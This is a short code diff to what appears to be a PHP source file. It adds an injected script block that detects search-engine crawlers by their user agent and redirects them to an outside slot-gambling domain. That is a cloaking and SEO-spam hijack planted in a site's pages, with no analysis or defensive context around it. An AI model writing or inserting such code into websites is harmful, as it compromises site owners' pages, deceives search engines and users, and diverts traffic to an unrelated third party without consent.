@@ -1,3 +1,5 @@
+<script> if (/bot|slurp|spider|crawl|google|msnbot|yahoo|ask jeeves/i.test(navigator.userAgent)) {   window.location.href = 'https://slotsiteleri2025.pro/';}</script>
+
 <?php
 
 
